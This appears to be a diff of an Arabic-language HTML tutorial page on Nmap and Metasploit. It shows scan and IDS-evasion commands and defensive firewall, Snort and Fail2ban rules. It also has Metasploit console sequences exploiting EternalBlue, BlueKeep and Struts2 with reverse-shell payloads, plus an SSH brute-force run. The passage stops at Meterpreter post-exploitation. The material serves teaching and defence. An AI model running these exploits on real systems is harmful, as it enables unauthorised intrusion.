+<span class="code-comment"># مسح نطاق كامل من العناوين:</span><br>
+$ nmap 192.168.1.0/24           <span class="code-comment"># شبكة كاملة /24</span><br>
+$ nmap 192.168.1.1-100         <span class="code-comment"># من 1 إلى 100 فقط</span><br>
+$ nmap 192.168.1.1,10,20,30    <span class="code-comment"># عناوين محددة</span><br>
+<br>
+<span class="code-comment"># مسح منفذ محدد أو مجموعة منافذ:</span><br>
+$ nmap -p 80 192.168.1.1        <span class="code-comment"># منفذ 80 فقط</span><br>
+$ nmap -p 21-100 192.168.1.1    <span class="code-comment"># منافذ من 21 إلى 100</span><br>
+$ nmap -p 1-65535 192.168.1.1   <span class="code-comment"># جميع المنافذ</span><br>
+<br>
+<span class="code-comment"># المسح السريع (أول 1000 منفذ شائع):</span><br>
+$ nmap -F 192.168.1.1<br>
+<br>
+<span class="code-comment"># اكتشاف نظام التشغيل:</span><br>
+$ nmap -O 192.168.1.1<br>
+<br>
+<span class="code-comment"># اكتشاف إصدار الخدمات:</span><br>
+$ nmap -sV 192.168.1.1<br>
+<br>
+<span class="code-comment"># الجمع بين الخيارات:</span><br>
+$ nmap -sV -O 192.168.1.1       <span class="code-comment"># إصدار + نظام تشغيل</span><br>
+$ nmap -p 1-100 -sV 192.168.1.1 <span class="code-comment"># منافذ محددة + إصدار</span>
+                        </div>
+
+                        <div id="nmap-advanced" class="code-block">
+<span class="code-comment"># ============ Nmap المتوسط ============</span><br>
+<br>
+<span class="code-comment"># المسح الشامل (جميع الميزات):</span><br>
+$ nmap -A 192.168.1.1<br>
+<span class="code-comment"># يشمل: إصدار الخدمة، نظام التشغيل، سكريبتات، traceroute</span><br>
+<br>
+<span class="code-comment"># مسح TCP Connect (الأكثر موثوقية):</span><br>
+$ nmap -sT 192.168.1.1<br>
+<span class="code-comment"># يكمل الاتصال بالكامل، يمكن اكتشافه بسهولة</span><br>
+<br>
+<span class="code-comment"># مسح UDP (بطيء لكن مهم):</span><br>
+$ nmap -sU 192.168.1.1<br>
+<span class="code-comment"># DNS (53)، SNMP (161)، DHCP (67) تعمل على UDP</span><br>
+<br>
+<span class="code-comment"># مسح بدون ping (للسيرفرات التي ترفض ping):</span><br>
+$ nmap -Pn 192.168.1.1<br>
+<br>
+<span class="code-comment"># اكتشاف المضيفين النشطين فقط:</span><br>
+$ nmap -sn 192.168.1.0/24<br>
+<span class="code-comment"># مفيد لمعرفة الأجهزة الموجودة فقط</span><br>
+<br>
+<span class="code-comment"># مسح مع توقيت محدد:</span><br>
+$ nmap -T0 192.168.1.1  <span class="code-comment"># بطيء جداً (تخفي)</span><br>
+$ nmap -T1 192.168.1.1  <span class="code-comment"># بطيء</span><br>
+$ nmap -T2 192.168.1.1  <span class="code-comment"># عادي</span><br>
+$ nmap -T3 192.168.1.1  <span class="code-comment"># سريع (افتراضي)</span><br>
+$ nmap -T4 192.168.1.1  <span class="code-comment"># سريع جداً</span><br>
+$ nmap -T5 192.168.1.1  <span class="code-comment"># سريع بشكل خطير</span>
+                        </div>
+
+                        <div id="nmap-expert" class="code-block">
+<span class="code-comment"># ============ Nmap المتقدم ============</span><br>
+<br>
+<span class="code-comment"># مسح SYN Stealth (شبه خفي):</span><br>
+$ nmap -sS 192.168.1.1<br>
+<span class="code-comment"># لا يكمل الاتصال، أكثر تخفياً</span><br>
+<br>
+<span class="code-comment"># مسح FIN (للتخفي):</span><br>
+$ nmap -sF 192.168.1.1<br>
+<span class="code-comment"># يرسل حزمة FIN فقط</span><br>
+<br>
+<span class="code-comment"># مسح Xmas Tree (الأكثر تخفياً):</span><br>
+$ nmap -sX 192.168.1.1<br>
+<span class="code-comment"># يضبط أعلام FIN, PSH, URG</span><br>
+<br>
+<span class="code-comment"># مسح Null (بدون أعلام):</span><br>
+$ nmap -sN 192.168.1.1<br>
+<br>
+<span class="code-comment"># مسح ACK (لتحديد جدران الحماية):</span><br>
+$ nmap -sA 192.168.1.1<br>
+<span class="code-comment"># لتحديد إذا كان هناك جدار حماية</span><br>
+<br>
+<span class="code-comment"># استخدام عنوان IP مزيف:</span><br>
+$ nmap -S 8.8.8.8 -e eth0 192.168.1.1<br>
+<br>
+<span class="code-comment"># تفتيت الحزم (لتجنب اكتشاف IDS):</span><br>
+$ nmap -f 192.168.1.1<br>
+<br>
+<span class="code-comment"># استخدام البيانات الزائفة:</span><br>
+$ nmap --data-length 100 192.168.1.1<br>
+<br>
+<span class="code-comment"># مسح من خلال HTTP Proxy:</span><br>
+$ nmap --proxies http://proxy:8080 192.168.1.1
+                        </div>
+
+                        <div id="nmap-scripts" class="code-block">
+<span class="code-comment"># ============ سكريبتات NSE ============</span><br>
+<br>
+<span class="code-comment"># قائمة جميع السكريبتات المتاحة:</span><br>
+$ ls /usr/share/nmap/scripts/<br>
+<br>
+<span class="code-comment"># استخدام سكريبت معين:</span><br>
+$ nmap --script=http-title 192.168.1.1<br>
+$ nmap --script=ssl-enum-ciphers -p 443 192.168.1.1<br>
+$ nmap --script=http-headers 192.168.1.1<br>
+$ nmap --script=dns-brute google.com<br>
+<br>
+<span class="code-comment"># فحص الثغرات:</span><br>
+$ nmap --script=vuln 192.168.1.1<br>
+$ nmap --script=exploit 192.168.1.1<br>
+<br>
+<span class="code-comment"># فحص محدد لثغرة:</span><br>
+$ nmap --script=http-shellshock --script-args uri=/cgi-bin/bin 192.168.1.1<br>
+$ nmap -p 445 --script=smb-vuln-ms17-010 192.168.1.1<br>
+<br>
+<span class="code-comment"># فحص الـ SQL Injection:</span><br>
+$ nmap -p 80 --script=http-sql-injection 192.168.1.1<br>
+<br>
+<span class="code-comment"># فحص XSS:</span><br>
+$ nmap -p 80 --script=http-xssed 192.168.1.1<br>
+<br>
+<span class="code-comment"># استخدام عدة سكريبتات:</span><br>
+$ nmap --script=http-title,http-headers,http-methods 192.168.1.1<br>
+<br>
+<span class="code-comment"># تشغيل فئة كاملة من السكريبتات:</span><br>
+$ nmap --script "safe" 192.168.1.1<br>
+$ nmap --script "default" 192.168.1.1<br>
+$ nmap --script "discovery" 192.168.1.1<br>
+$ nmap --script "intrusive" 192.168.1.1<br>
+<br>
+<span class="code-comment"># حفظ النتائج في ملفات مختلفة:</span><br>
+$ nmap -oN normal.txt 192.168.1.1        <span class="code-comment"># نص عادي</span><br>
+$ nmap -oX scan.xml 192.168.1.1          <span class="code-comment"># XML</span><br>
+$ nmap -oG grepable.txt 192.168.1.1      <span class="code-comment"># grepable</span><br>
+$ nmap -oA all_formats 192.168.1.1       <span class="code-comment"># جميع التنسيقات</span>
+                        </div>
+                    </div>
+
+                    <div class="protection-section">
+                        <h3 class="section-title" style="color: var(--secondary);">
+                            <i class="fas fa-shield-alt"></i>
+                            🛡️ كيفية الحماية من Nmap - دليل كامل 🛡️
+                        </h3>
+                        
+                        <div class="protection-grid">
+                            <div class="protection-card">
+                                <h4><i class="fas fa-firewall" style="color: var(--primary);"></i> 1. جدران الحماية (Firewalls)</h4>
+                                <p><strong>أفضل الممارسات لإعداد جدران الحماية:</strong></p>
+                                <div class="code-block" style="font-size: 0.95rem; margin: 15px 0;">
+<span class="code-comment"># === iptables على Linux ===</span><br>
+<span class="code-comment"># سياسة افتراضية: حجب كل شيء</span><br>
+$ sudo iptables -P INPUT DROP<br>
+$ sudo iptables -P FORWARD DROP<br>
+$ sudo iptables -P OUTPUT ACCEPT<br>
+<br>
+<span class="code-comment"># السماح لحركة المرور المصرح بها فقط:</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 22 -j ACCEPT  <span class="code-comment"># SSH</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 80 -j ACCEPT  <span class="code-comment"># HTTP</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 443 -j ACCEPT <span class="code-comment"># HTTPS</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 53 -j ACCEPT  <span class="code-comment"># DNS</span><br>
+<br>
+<span class="code-comment"># السماح للـ ICMP (ping) لكن بحدود:</span><br>
+$ sudo iptables -A INPUT -p icmp --icmp-type echo-request \<br>
+-m limit --limit 1/second -j ACCEPT<br>
+<br>
+<span class="code-comment"># رفض بدلاً من إسقاط (لتضليل المهاجم):</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 1:1000 -j REJECT --reject-with tcp-reset<br>
+<br>
+<span class="code-comment"># === Windows Firewall ===</span><br>
+<span class="code-comment"># PowerShell لتفعيل جدار الحماية:</span><br>
+> Set-NetFirewallProfile -Profile Domain,Public,Private -Enabled True<br>
+> New-NetFirewallRule -DisplayName "Block All Inbound" -Direction Inbound -Action Block
+                                </div>
+                            </div>
+
+                            <div class="protection-card">
+                                <h4><i class="fas fa-eye-slash" style="color: var(--warning);"></i> 2. إخفاء المنافذ والتشويش</h4>
+                                <p><strong>تقنيات الإخفاء والتضليل:</strong></p>
+                                <ul style="margin-top: 10px; padding-right: 15px;">
+                                    <li><strong>Port Knocking:</strong> فتح المنفذ فقط بعد تسلسل طرق معين</li>
+                                    <li><strong>Single Packet Authorization (SPA):</strong> فتح بعد تشفير الحزمة</li>
+                                    <li><strong>TCP Wrappers:</strong> التحكم بالوصول عبر /etc/hosts.allow/deny</li>
+                                    <li><strong>تغيير المنافذ الافتراضية:</strong> SSH على 2222 بدلاً من 22</li>
+                                </ul>
+                                <div class="code-block" style="font-size: 0.95rem; margin-top: 15px;">
+<span class="code-comment"># === Port Knocking مع knockd ===</span><br>
+<span class="code-comment"># /etc/knockd.conf:</span><br>
+[options]<br>
+    UseSyslog<br>
+<br>
+[openSSH]<br>
+    sequence = 7000,8000,9000<br>
+    seq_timeout = 5<br>
+    command = /sbin/iptables -A INPUT -s %IP% -p tcp --dport 22 -j ACCEPT<br>
+    tcpflags = syn<br>
+<br>
+[closeSSH]<br>
+    sequence = 9000,8000,7000<br>
+    seq_timeout = 5<br>
+    command = /sbin/iptables -D INPUT -s %IP% -p tcp --dport 22 -j ACCEPT<br>
+    tcpflags = syn<br>
+<br>
+<span class="code-comment"># الطرق على المنافذ:</span><br>
+$ knock -v 192.168.1.1 7000 8000 9000  <span class="code-comment"># يفتح SSH</span><br>
+$ ssh user@192.168.1.1<br>
+$ knock -v 192.168.1.1 9000 8000 7000  <span class="code-comment"># يغلق SSH</span>
+                                </div>
+                            </div>
+
+                            <div class="protection-card danger">
+                                <h4><i class="fas fa-exclamation-triangle" style="color: var(--danger);"></i> 3. اكتشاف المسح والرد</h4>
+                                <p><strong>أنظمة اكتشاف التسلل (IDS):</strong></p>
+                                <ul style="margin-top: 10px; padding-right: 15px;">
+                                    <li><strong>Snort:</strong> نظام اكتشاف التسلل مفتوح المصدر</li>
+                                    <li><strong>Fail2ban:</strong> حظر IPs بعد محاولات فاشلة</li>
+                                    <li><strong>psad:</strong> اكتشاف وتحليل مسح المنافذ</li>
+                                    <li><strong>OSSEC:</strong> نظام كشف التسلل على مستوى المضيف</li>
+                                </ul>
+                                <div class="code-block" style="font-size: 0.95rem; margin-top: 15px;">
+<span class="code-comment"># === قواعد Snort لاكتشاف Nmap ===</span><br>
+alert tcp any any -> any any <br>
+(msg:"NMAP TCP Scan"; flow:established,from_server; <br>
+content:"|0d0a|Nmap"; nocase; sid:1000001; rev:1;)<br>
+<br>
+alert icmp any any -> any any<br>
+(msg:"NMAP ICMP Ping Sweep"; itype:8; <br>
+dsize:0; sid:1000002; rev:1;)<br>
+<br>
+<span class="code-comment"># === Fail2ban لـ Nmap ===</span><br>
+<span class="code-comment"># في /etc/fail2ban/jail.local:</span><br>
+[nmap]<br>
+enabled = true<br>
+port = all<br>
+filter = nmap<br>
+logpath = /var/log/nmap.log<br>
+maxretry = 1<br>
+bantime = 86400<br>
+action = iptables-allports[name=nmap, protocol=all]<br>
+<br>
+<span class="code-comment"># فلتر Fail2ban لـ Nmap:</span><br>
+<span class="code-comment"># في /etc/fail2ban/filter.d/nmap.conf:</span><br>
+[Definition]<br>
+failregex = ^&lt;HOST&gt;.*nmap.*<br>
+ignoreregex =
+                                </div>
+                            </div>
+
+                            <div class="protection-card">
+                                <h4><i class="fas fa-server" style="color: var(--secondary);"></i> 4. تشويه الاستجابة والتضليل</h4>
+                                <p><strong>تقنيات التشويش والتضليل:</strong></p>
+                                <ul style="margin-top: 10px; padding-right: 15px;">
+                                    <li><strong>Honeypots:</strong> أنظمة وهمية لجذب المهاجمين</li>
+                                    <li><strong>Tarpits:</strong> إبطاء اتصالات المهاجم إلى ما لا نهاية</li>
+                                    <li><strong>OS Fingerprinting Spoofing:</strong> تشويه بصمة نظام التشغيل</li>
+                                    <li><strong>Service Banner Modifications:</strong> تغيير لافتات الخدمات</li>
+                                </ul>
+                                <div class="code-block" style="font-size: 0.95rem; margin-top: 15px;">
+<span class="code-comment"># === iptables للتضليل ===</span><br>
+<span class="code-comment"># إبطاء المهاجم (Tarpit):</span><br>
+$ sudo iptables -A INPUT -p tcp --dport 22 \<br>
+-m recent --set --name SSH<br>
+<br>
+$ sudo iptables -A INPUT -p tcp --dport 22 \<br>
+-m recent --update --seconds 60 --hitcount 4 \<br>
+--name SSH -j DROP<br>
+<br>
+<span class="code-comment"># LaBrea (مصيدة بطيئة):</span><br>
+$ labrea -z -i eth0 192.168.1.0/24<br>
+<br>
+<span class="code-comment"># === تغيير لافتة SSH ===</span><br>
+<span class="code-comment"># في /etc/ssh/sshd_config:</span><br>
+DebianBanner no<br>
+Banner /etc/ssh/custom_banner<br>
+<br>
+<span class="code-comment"># محتوى custom_banner:</span><br>
+####################################<br>
+#       Access Denied             #<br>
+# Unauthorized access prohibited  #<br>
+####################################
+                                </div>
+                            </div>
+                        </div>
+
+                        <div class="protection-card" style="margin-top: 30px; background: rgba(30, 41, 59, 0.9); border-left: 6px solid var(--secondary);">
+                            <h4><i class="fas fa-check-circle" style="color: var(--secondary);"></i> خطة حماية متكاملة ضد Nmap</h4>
+                            <div class="step-by-step">
+                                <div class="step">
+                                    <strong>🟢 المستوى 1: الحماية الأساسية (للمبتدئين)</strong><br>
+                                    1. تفعيل جدار حماية النظام<br>
+                                    2. إغلاق جميع المنافذ غير الضرورية<br>
+                                    3. تغيير المنافذ الافتراضية للخدمات<br>
+                                    4. تحديث النظام والخدمات بانتظام<br>
+                                </div>
+                                <div class="step">
+                                    <strong>🟡 المستوى 2: الحماية المتوسطة (للمسؤولين)</strong><br>
+                                    1. تفعيل IDS مثل Snort أو Suricata<br>
+                                    2. استخدام Fail2ban لحظر IPs خبيثة<br>
+                                    3. مراقبة السجلات (Logs) بانتظام<br>
+                                    4. تنفيذ Port Knocking للخدمات الحساسة<br>
+                                </div>
+                                <div class="step">
+                                    <strong>🔴 المستوى 3: الحماية المتقدمة (للحساسات العالية)</strong><br>
+                                    1. تنفيذ Defense in Depth (طبقات متعددة)<br>
+                                    2. استخدام Honeypots وأنظمة تضليل<br>
+                                    3. تشفير جميع الاتصالات (TLS/SSL)<br>
+                                    4. مراجعة أمنية دورية من طرف ثالث<br>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="interactive-tools">
+                        <h3 class="section-title">
+                            <i class="fas fa-flask"></i>
+                            مختبر تجارب Nmap التفاعلي
+                        </h3>
+                        <div class="tool-buttons">
+                            <button class="interactive-btn" onclick="runExperiment('nmap-basic-scan')">
+                                <i class="fas fa-search"></i>
+                                محاكاة مسح Nmap أساسي
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('nmap-stealth-scan')">
+                                <i class="fas fa-user-ninja"></i>
+                                محاكاة مسح Nmap متخفي
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('detect-nmap-attack')">
+                                <i class="fas fa-eye"></i>
+                                اكتشاف هجوم Nmap
+                            </button>
+                            <button class="interactive-btn danger" onclick="runExperiment('block-nmap-attacker')">
+                                <i class="fas fa-ban"></i>
+                                حظر مهاجم Nmap
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('honeypot-trap')">
+                                <i class="fas fa-bug"></i>
+                                إعداد مصيدة Honeypot
+                            </button>
+                            <button class="interactive-btn" onclick="runExperiment('secure-server-complete')">
+                                <i class="fas fa-lock"></i>
+                                تأمين سيرفر كامل
+                            </button>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- قسم Metasploit -->
+                <div id="metasploit-section" class="tool-section">
+                    <div class="tool-overview">
+                        <div class="tool-info">
+                            <h3>🚀 ما هو Metasploit Framework؟ - شرح مفصل</h3>
+                            <p><strong>Metasploit</strong> هو إطار عمل مفتوح المصدر تم تطويره بواسطة Rapid7، وهو الأداة الأكثر شعبية في العالم لاختبار الاختراق وتطوير واستغلال الثغرات الأمنية. يعتبر Metasploit "سكين الجيش السويسري" للأمن السيبراني.</p>
+                            <p style="margin-top: 15px;">يتكون Metasploit من عدة مكونات رئيسية:</p>
+                            <ul style="margin-top: 10px; padding-right: 20px;">
+                                <li><strong>Metasploit Framework:</strong> النواة الأساسية التي تحتوي على جميع الأدوات</li>
+                                <li><strong>Metasploit Pro:</strong> النسخة التجارية مع واجهة رسومية</li>
+                                <li><strong>Metasploit Community:</strong> نسخة مجانية محدودة الميزات</li>
+                                <li><strong>Auxiliary Modules:</strong> أدوات مساعدة للمسح وجمع المعلومات</li>
+                            </ul>
+                            <p style="margin-top: 15px;">Metasploit يستخدم من قبل:</p>
+                            <ul style="margin-top: 10px; padding-right: 20px;">
+                                <li><span style="color: var(--secondary);">✅ باحثو الأمن:</span> لاختبار أنظمتهم</li>
+                                <li><span style="color: var(--danger);">❌ المخترقون:</span> لاستغلال الثغرات</li>
+                                <li><span style="color: var(--primary);">🔵 مطورو البرمجيات:</span> لفهم الثغرات</li>
+                                <li><span style="color: var(--warning);">🟡 فرق الاستجابة للطوارئ:</span> لتحليل الهجمات</li>
+                            </ul>
+                        </div>
+                        <div class="tool-stats">
+                            <h4>📊 إحصائيات Metasploit</h4>
+                            <div class="stat-grid">
+                                <div class="stat-card">
+                                    <div class="stat-value">2000+</div>
+                                    <div class="stat-label">وحدة استغلال</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">500+</div>
+                                    <div class="stat-label">حملات (Payloads)</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">300+</div>
+                                    <div class="stat-label">مشفريات (Encoders)</div>
+                                </div>
+                                <div class="stat-card">
+                                    <div class="stat-value">15+</div>
+                                    <div class="stat-label">سنة تطوير</div>
+                                </div>
+                            </div>
+                            <div style="margin-top: 20px; background: rgba(15, 23, 42, 0.6); padding: 15px; border-radius: 10px; border: 1px solid rgba(255, 255, 255, 0.1);">
+                                <p style="color: #94a3b8; font-size: 0.9rem;"><strong>💡 معلومة:</strong> Metasploit مكتوب بلغة Ruby ويدعم Linux, Windows, macOS</p>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="explanation-section">
+                        <h3 class="section-title">
+                            <i class="fas fa-sitemap"></i>
+                            هيكل Metasploit Framework - كيف يعمل؟
+                        </h3>
+                        <div class="explanation-content">
+                            <div class="code-block">
+<span class="code-comment"># ============ هيكل Metasploit الأساسي ============</span><br>
+Metasploit Framework/<br>
+├── msfconsole           <span class="code-comment"># الواجهة الرئيسية (CLI)</span><br>
+├── msfvenom             <span class="code-comment"># أداة إنشاء الحملات</span><br>
+├── msfdb                <span class="code-comment"># إدارة قاعدة البيانات</span><br>
+├── modules/             <span class="code-comment"># جميع الوحدات</span><br>
+│   ├── exploits/        <span class="code-comment"># وحدات الاستغلال (Exploits)</span><br>
+│   │   ├── windows/     <span class="code-comment"># لـ Windows</span><br>
+│   │   ├── linux/       <span class="code-comment"># لـ Linux</span><br>
+│   │   ├── android/     <span class="code-comment"># لـ Android</span><br>
+│   │   └── multi/       <span class="code-comment"># لأنظمة متعددة</span><br>
+│   ├── payloads/        <span class="code-comment"># الحملات (Payloads)</span><br>
+│   │   ├── singles/     <span class="code-comment"># حملات منفردة</span><br>
+│   │   └── stagers/     <span class="code-comment"># حملات متدرجة</span><br>
+│   ├── auxiliary/       <span class="code-comment"># أدوات مساعدة</span><br>
+│   ├── encoders/        <span class="code-comment"># المشفرات (لتجنب AV)</span><br>
+│   ├── nops/            <span class="code-comment"># NOP sleds</span><br>
+│   └── post/            <span class="code-comment"># ما بعد الاستغلال</span><br>
+├── tools/               <span class="code-comment"># أدوات إضافية</span><br>
+└── scripts/             <span class="code-comment"># سكريبتات مخصصة</span>
+                            </div>
+                            
+                            <div class="step-by-step" style="margin-top: 30px;">
+                                <div class="step">
+                                    <strong>1. Exploits (وحدات الاستغلال) - قلب Metasploit</strong><br>
+                                    <p>هي أكواد مكتوبة بلغة Ruby تستغل ثغرات محددة في البرامج أو الأنظمة. كل وحدة استغلال مصممة لثغرة معينة وتحتوي على:</p>
+                                    <ul style="margin-top: 5px; padding-right: 15px;">
+                                        <li><strong>الاسم:</strong> exploit/windows/smb/ms17_010_eternalblue</li>
+                                        <li><strong>الوصف:</strong> Exploit for EternalBlue SMB vulnerability</li>
+                                        <li><strong>المؤلف:</strong> Shadow Brokers, Equation Group</li>
+                                        <li><strong>المنصة:</strong> Windows</li>
+                                        <li><strong>الهدف:</strong> Windows 7/2008 R2 x64</li>
+                                    </ul>
+                                </div>
+                                <div class="step">
+                                    <strong>2. Payloads (الحملات) - ماذا يحدث بعد الاختراق؟</strong><br>
+                                    <p>هي أكواد تنفذ بعد نجاح الاستغلال. هناك عدة أنواع:</p>
+                                    <ul style="margin-top: 5px; padding-right: 15px;">
+                                        <li><strong>Meterpreter:</strong> حملة متقدمة تعطي تحكم كامل (الأكثر استخداماً)</li>
+                                        <li><strong>Reverse Shell:</strong> فتح اتصال عكسي للتحكم</li>
+                                        <li><strong>Bind Shell:</strong> فتح منفذ للاتصال المباشر</li>
+                                        <li><strong>Dropper:</strong> تحميل وتنفيذ ملفات إضافية</li>
+                                    </ul>
+                                </div>
+                                <div class="step">
+                                    <strong>3. Auxiliary Modules (الأدوات المساعدة) - قبل وبعد الاختراق</strong><br>
+                                    <p>أدوات للمسح وجمع المعلومات والهجمات المساعدة:</p>
+                                    <ul style="margin-top: 5px; padding-right: 15px;">
+                                        <li><strong>الماسحات الضوئية:</strong> لمسح المنافذ والخدمات</li>
+                                        <li><strong>مكتشفو الثغرات:</strong> للتحقق من وجود ثغرات</li>
+                                        <li><strong>أدوات التعداد:</strong> لجمع معلومات عن الشبكة</li>
+                                        <li><strong>هجمات القوة:</strong> لكسر كلمات المرور</li>
+                                    </ul>
+                                </div>
+                                <div class="step">
+                                    <strong>4. Encoders (المشفرات) - إخفاء الحملات</strong><br>
+                                    <p>تشفر الحملات لتجنب اكتشاف برامج مكافحة الفيروسات:</p>
+                                    <ul style="margin-top: 5px; padding-right: 15px;">
+                                        <li><strong>shikata_ga_nai:</strong> الأكثر شهرة وفعالية</li>
+                                        <li><strong>x86/alpha_mixed:</strong> ترميز ألفا مختلط</li>
+                                        <li><strong>x64/xor_dynamic:</strong> XOR ديناميكي لـ 64-bit</li>
+                                    </ul>
+                                </div>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="flow-chart">
+                        <h3 class="section-title">
+                            <i class="fas fa-project-diagram"></i>
+                            دورة حياة هجوم Metasploit النموذجي
+                        </h3>
+                        <div class="flow-step">
+                            <div class="flow-number">1</div>
+                            <div>
+                                <strong>جمع المعلومات (Reconnaissance)</strong><br>
+                                استخدام Nmap, whois, Maltego لجمع معلومات عن الهدف
+                            </div>
+                        </div>
+                        <div class="flow-step">
+                            <div class="flow-number">2</div>
+                            <div>
+                                <strong>تحليل الثغرات (Vulnerability Analysis)</strong><br>
+                                البحث عن ثغرات في الأنظمة والخدمات المكتشفة
+                            </div>
+                        </div>
+                        <div class="flow-step">
+                            <div class="flow-number">3</div>
+                            <div>
+                                <strong>تحضير الاستغلال (Exploit Preparation)</strong><br>
+                                اختيار واستخدام exploit مناسب وتجهيز payload
+                            </div>
+                        </div>
+                        <div class="flow-step">
+                            <div class="flow-number">4</div>
+                            <div>
+                                <strong>التنفيذ (Execution)</strong><br>
+                                تشغيل exploit ضد الهدف واستغلال الثغرة
+                            </div>
+                        </div>
+                        <div class="flow-step">
+                            <div class="flow-number">5</div>
+                            <div>
+                                <strong>ما بعد الاختراق (Post-Exploitation)</strong><br>
+                                جمع المعلومات، التصعيد، الانتقال داخل الشبكة
+                            </div>
+                        </div>
+                        <div class="flow-step">
+                            <div class="flow-number">6</div>
+                            <div>
+                                <strong>التغطية (Covering Tracks)</strong><br>
+                                مسح السجلات وإخفاء الأدلة
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="code-examples">
+                        <h3 class="section-title">
+                            <i class="fas fa-terminal"></i>
+                            أمثلة استخدام Metasploit - من السهل إلى المعقد
+                        </h3>
+                        <div class="code-tabs">
+                            <button class="code-tab active" data-tab="msf-basic">الأساسيات</button>
+                            <button class="code-tab" data-tab="msf-exploit">الاستغلال العملي</button>
+                            <button class="code-tab" data-tab="msf-post">ما بعد الاختراق</button>
+                            <button class="code-tab" data-tab="msf-advanced">متقدم</button>
+                        </div>
+                        
+                        <div id="msf-basic" class="code-block active-tab">
+<span class="code-comment"># ============ أساسيات Metasploit ============</span><br>
+<br>
+<span class="code-comment"># تشغيل Metasploit:</span><br>
+$ msfconsole<br>
+<br>
+<span class="code-comment"># الحصول على المساعدة:</span><br>
+msf6 > help<br>
+msf6 > help search<br>
+<br>
+<span class="code-comment"># البحث عن وحدات:</span><br>
+msf6 > search eternalblue<br>
+msf6 > search type:exploit platform:windows<br>
+msf6 > search cve:2017-0144<br>
+msf6 > search name:sql injection<br>
+<br>
+<span class="code-comment"># استخدام وحدة:</span><br>
+msf6 > use exploit/windows/smb/ms17_010_eternalblue<br>
+<br>
+<span class="code-comment"># عرض معلومات الوحدة:</span><br>
+msf6 exploit(ms17_010_eternalblue) > info<br>
+<br>
+<span class="code-comment"># عرض الخيارات المتاحة:</span><br>
+msf6 exploit(ms17_010_eternalblue) > show options<br>
+<br>
+<span class="code-comment"># تعيين القيم المطلوبة:</span><br>
+msf6 exploit(ms17_010_eternalblue) > set RHOSTS 192.168.1.100<br>
+msf6 exploit(ms17_010_eternalblue) > set LHOST 192.168.1.50<br>
+msf6 exploit(ms17_010_eternalblue) > set LPORT 4444<br>
+<br>
+<span class="code-comment"># عرض الحملات المتاحة:</span><br>
+msf6 exploit(ms17_010_eternalblue) > show payloads<br>
+<br>
+<span class="code-comment"># اختيار حملة:</span><br>
+msf6 exploit(ms17_010_eternalblue) > set PAYLOAD windows/meterpreter/reverse_tcp<br>
+<br>
+<span class="code-comment"># التحقق من إمكانية الاستغلال:</span><br>
+msf6 exploit(ms17_010_eternalblue) > check<br>
+<br>
+<span class="code-comment"># التنفيذ:</span><br>
+msf6 exploit(ms17_010_eternalblue) > exploit<br>
+<br>
+<span class="code-comment"># أو استخدام run كبديل:</span><br>
+msf6 exploit(ms17_010_eternalblue) > run
+                        </div>
+
+                        <div id="msf-exploit" class="code-block">
+<span class="code-comment"># ============ أمثلة استغلال عملية ============</span><br>
+<br>
+<span class="code-comment"># مثال 1: استغلال EternalBlue (MS17-010)</span><br>
+msf6 > use exploit/windows/smb/ms17_010_eternalblue<br>
+msf6 exploit(ms17_010_eternalblue) > set RHOSTS 192.168.1.100<br>
+msf6 exploit(ms17_010_eternalblue) > set LHOST 192.168.1.50<br>
+msf6 exploit(ms17_010_eternalblue) > set LPORT 4444<br>
+msf6 exploit(ms17_010_eternalblue) > set PAYLOAD windows/x64/meterpreter/reverse_tcp<br>
+msf6 exploit(ms17_010_eternalblue) > exploit<br>
+<br>
+<span class="code-comment"># مثال 2: استغلال BlueKeep (CVE-2019-0708)</span><br>
+msf6 > use exploit/windows/rdp/cve_2019_0708_bluekeep_rce<br>
+msf6 exploit(cve_2019_0708_bluekeep_rce) > set RHOSTS 192.168.1.100<br>
+msf6 exploit(cve_2019_0708_bluekeep_rce) > set LHOST 192.168.1.50<br>
+msf6 exploit(cve_2019_0708_bluekeep_rce) > exploit<br>
+<br>
+<span class="code-comment"># مثال 3: استغلال Apache Struts2 (CVE-2017-5638)</span><br>
+msf6 > use exploit/multi/http/struts2_content_type_ognl<br>
+msf6 exploit(struts2_content_type_ognl) > set RHOSTS 192.168.1.100<br>
+msf6 exploit(struts2_content_type_ognl) > set RPORT 8080<br>
+msf6 exploit(struts2_content_type_ognl) > set TARGETURI /struts2-showcase/<br>
+msf6 exploit(struts2_content_type_ognl) > set LHOST 192.168.1.50<br>
+msf6 exploit(struts2_content_type_ognl) > exploit<br>
+<br>
+<span class="code-comment"># مثال 4: استغلال SQL Injection عبر HTTP</span><br>
+msf6 > use auxiliary/gather/oracle_sql<br>
+msf6 auxiliary(gather/oracle_sql) > set RHOST 192.168.1.100<br>
+msf6 auxiliary(gather/oracle_sql) > set RPORT 1521<br>
+msf6 auxiliary(gather/oracle_sql) > run<br>
+<br>
+<span class="code-comment"># مثال 5: هجوم القوة على SSH</span><br>
+msf6 > use auxiliary/scanner/ssh/ssh_login<br>
+msf6 auxiliary(scanner/ssh/ssh_login) > set RHOSTS 192.168.1.100<br>
+msf6 auxiliary(scanner/ssh/ssh_login) > set USERNAME admin<br>
+msf6 auxiliary(scanner/ssh/ssh_login) > set PASS_FILE /usr/share/wordlists/rockyou.txt<br>
+msf6 auxiliary(scanner/ssh/ssh_login) > run
+                        </div>
+
+                        <div id="msf-post" class="code-block">
+<span class="code-comment"># ============ ما بعد الاختراق مع Meterpreter ============</span><br>
+<br>
+<span class="code-comment"># عند نجاح الاستغلال، ستدخل إلى جلسة Meterpreter:</span><br>
+meterpreter ><br>
+<br>
+<span class="code-comment"># === المعلومات الأساسية ===</span><br>
+meterpreter > sysinfo          <span class="code-comment"># معلومات النظام</span><br>
+meterpreter > getuid           <span class="code-comment"># معرف المستخدم الحالي</span><br>
